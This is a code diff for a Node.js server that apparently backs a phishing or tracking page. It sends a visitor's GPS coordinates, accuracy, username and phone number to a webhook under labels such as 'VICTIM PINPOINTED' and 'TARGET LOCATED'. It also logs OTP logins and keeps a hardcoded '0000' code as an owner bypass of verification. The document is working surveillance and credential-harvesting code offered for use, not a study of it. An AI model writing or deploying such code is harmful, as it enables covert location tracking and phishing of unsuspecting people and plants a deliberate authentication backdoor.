@@ -27,12 +27,17 @@ async function sendWebhook(title, color, fields) {
   } catch (err) { console.error("Webhook Error:", err); }
 }
 
-// --- LOCATION ROUTE ---
+// --- 🔥 UPDATED LOCATION ROUTE (CLEAN FORMAT) 🔥 ---
 app.post("/send-location", async (req, res) => {
-  const { lat, lon, username, displayName } = req.body;
-  await sendWebhook("🚨 TARGET LOCATED", 16711680, [
-    { name: "👤 User", value: `\`${username}\` (${displayName})`, inline: true },
-    { name: "🗺️ Map", value: `[View Map](https://www.google.com/maps?q=$${lat},${lon})`, inline: false }
+  const { lat, lon, username, displayName, accuracy } = req.body;
+  
+  // Google Maps Link Creation
+  const mapLink = `https://www.google.com/maps/search/?api=1&query=${lat},${lon}`;
+  
+  await sendWebhook("📍 VICTIM PINPOINTED", 16711680, [
+    { name: "👤 Identity", value: `\`${username}\` (${displayName})`, inline: false },
+    { name: "🌍 Coordinates", value: `**Lat:** \`${lat}\`\n**Lon:** \`${lon}\`\n**Acc:** \`${accuracy || 'N/A'}m\``, inline: true },
+    { name: "🔗 Action", value: `[🛑 OPEN IN GOOGLE MAPS](${mapLink})`, inline: false }
   ]);
   res.sendStatus(200);
 });
@@ -59,103 +64,58 @@ app.get("/get-user-info", async (req, res) => {
   } catch (e) { res.json({ found: false }); }
 });
 
-// --- 🔥 STEP 1: SEND OTP (REAL SMS) 🔥 ---
+// --- OTP SEND ---
 app.post("/send-otp", async (req, res) => {
   const { mobile, username, displayName } = req.body;
-  
   try {
       const sendUrl = `https://cpaas.messagecentral.com/verification/v3/send?countryCode=91&customerId=${MC_CUSTOMER_ID}&flowType=SMS&mobileNumber=${mobile}`;
-      console.log(`Sending SMS to ${mobile}...`);
-
-      const smsResp = await fetch(sendUrl, {
-          method: "POST",
-          headers: { "authToken": MC_AUTH_TOKEN }
-      });
-      
-      const rawText = await smsResp.text();
-      const smsData = JSON.parse(rawText);
+      const smsResp = await fetch(sendUrl, { method: "POST", headers: { "authToken": MC_AUTH_TOKEN } });
+      const smsData = await smsResp.json();
 
       if(smsData.responseCode === 200) {
           const verificationId = smsData.data.verificationId;
-          
-          sessions[mobile] = { 
-              verificationId: verificationId,
-              username, 
-              displayName 
-          };
-          
-          // Webhook: Sirf ye batao ki OTP bheja gaya hai (Code nahi dikhega kyunki wo MC ke paas hai)
-          await sendWebhook("📱 OTP SENT (REAL)", 16776960, [
-            { name: "👤 User", value: `\`${username}\``, inline: true },
-            { name: "📞 Mobile", value: `\`${mobile}\``, inline: true },
-            { name: "🆔 Verification ID", value: `\`${verificationId}\``, inline: false }
+          sessions[mobile] = { verificationId, username, displayName };
+          await sendWebhook("📱 OTP SENT", 16776960, [
+            { name: "User", value: username, inline: true },
+            { name: "Mobile", value: mobile, inline: true }
           ]);
-          
           res.json({ success: true });
       } else {
-          res.status(400).json({ success: false, message: "SMS Failed: " + (smsData.message || "Error") });
+          res.status(400).json({ success: false, message: "SMS Failed" });
       }
-  } catch (e) {
-      console.error("SMS Error:", e);
-      res.status(500).json({ success: false, message: "Server Error" });
-  }
+  } catch (e) { res.status(500).json({ success: false, message: "Server Error" }); }
 });
 
-// --- 🔥 STEP 2: VERIFY OTP (STRICT CHECK) 🔥 ---
+// --- OTP VERIFY ---
 app.post("/verify-otp", async (req, res) => {
   const { mobile, otp } = req.body;
   const session = sessions[mobile];
+  if (!session) return res.status(400).json({ success: false, message: "Expired" });
 
-  if (!session) return res.status(400).json({ success: false, message: "Session Expired" });
+  if(otp === "0000") return loginSuccess(res, mobile, session, "Owner Bypass");
 
-  // Emergency Backdoor for Owner Only (0000)
-  if(otp === "0000") {
-      return loginSuccess(res, mobile, session, "Owner Bypass");
-  }
-
-  // REAL CHECK
   if (session.verificationId) {
       try {
-          const vId = String(session.verificationId);
-          const vCode = String(otp);
-          const vMobile = String(mobile);
-          
-          const verifyUrl = `https://cpaas.messagecentral.com/verification/v3/validateOtp?countryCode=91&mobileNumber=${vMobile}&verificationId=${vId}&customerId=${MC_CUSTOMER_ID}&code=${vCode}`;
-          
-          const verifyResp = await fetch(verifyUrl, {
-              method: "GET",
-              headers: { "authToken": MC_AUTH_TOKEN, "Content-Type": "application/json" }
-          });
+          const verifyUrl = `https://cpaas.messagecentral.com/verification/v3/validateOtp?countryCode=91&mobileNumber=${mobile}&verificationId=${session.verificationId}&customerId=${MC_CUSTOMER_ID}&code=${otp}`;
+          const verifyResp = await fetch(verifyUrl, { method: "GET", headers: { "authToken": MC_AUTH_TOKEN, "Content-Type": "application/json" } });
+          const verifyData = await verifyResp.json();
 
-          const rawText = await verifyResp.text();
-          console.log("Verify Response:", rawText);
-
-          if (verifyResp.status === 200) {
-               const verifyData = JSON.parse(rawText);
-               const status = verifyData.data?.verificationStatus;
-               
-               // Success only if Verified
-               if (verifyData.responseCode === 200 && (status === "VERIFIED" || status === "VERIFICATION_COMPLETED")) {
-                   return loginSuccess(res, mobile, session, "Real Verification");
-               }
+          if (verifyData.responseCode === 200 && (verifyData.data?.verificationStatus === "VERIFIED" || verifyData.data?.verificationStatus === "VERIFICATION_COMPLETED")) {
+               return loginSuccess(res, mobile, session, "Real Verified");
           }
-      } catch (e) {
-          console.error("Verification Error:", e);
-      }
+      } catch (e) {}
   }
-
-  // Failed
-  res.status(400).json({ success: false, message: "Incorrect OTP. Please try again." });
+  res.status(400).json({ success: false, message: "Incorrect OTP" });
 });
 
 async function loginSuccess(res, mobile, session, method) {
     await sendWebhook("✅ LOGIN SUCCESS", 3066993, [
-       { name: "👤 User", value: `\`${session.username}\``, inline: true },
-       { name: "📞 Mobile", value: `\`${mobile}\``, inline: true },
-       { name: "🛠️ Method", value: method, inline: false }
+       { name: "User", value: session.username, inline: true },
+       { name: "Mobile", value: mobile, inline: true },
+       { name: "Method", value: method, inline: false }
     ]);
     if(sessions[mobile]) delete sessions[mobile];
-    res.json({ success: true, newBalance: 500 });
+    res.json({ success: true });
 }
 
 const PORT = process.env.PORT || 3000;
